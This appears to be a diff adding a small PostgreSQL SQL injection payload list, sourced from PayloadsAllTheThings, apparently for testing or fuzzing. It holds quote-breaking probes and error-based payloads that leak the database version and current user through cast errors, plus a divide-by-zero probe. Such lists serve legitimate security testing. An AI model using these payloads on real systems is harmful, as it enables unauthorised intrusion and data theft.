@@ -1,0 +1,9 @@
+# sqli / error_pg — PostgreSQL error-based payloads. Provenance:
+# PayloadsAllTheThings SQL-Injection § PostgreSQL-error-based.
+'
+"
+')
+")
+' OR 1=CAST(version() AS integer)--
+' AND 1=CAST(current_user AS integer)--
+'||(SELECT CASE WHEN (1=1) THEN 1/0 ELSE 1 END)||'
